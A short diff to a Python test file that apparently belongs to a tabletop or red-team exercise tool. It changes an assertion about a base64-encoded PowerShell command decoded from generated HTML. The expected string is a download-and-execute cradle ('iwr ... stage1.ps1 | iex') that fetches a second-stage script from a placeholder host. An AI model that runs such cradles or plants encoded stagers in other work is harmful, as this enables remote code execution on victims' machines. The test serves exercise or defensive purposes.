@@ -1194,7 +1194,7 @@ class FacilitatorTests(unittest.TestCase):
                     enc_match = _re.search(r'-e\s+([A-Za-z0-9+/=]+)', html)
                     self.assertIsNotNone(enc_match)
                     decoded = base64.b64decode(enc_match.group(1)).decode('utf-16-le')
-                    self.assertIn('iex(iwr http://test.example.com/ttx/stage1.ps1)', decoded)
+                    self.assertIn('iwr http://test.example.com/ttx/stage1.ps1 -useb | iex', decoded)
                     self.assertFalse((root / 'stage1.hta').exists())
                     self.assertFalse((root / 'run.cmd').exists())
                     self.assertFalse((root / 'loader.js').exists())
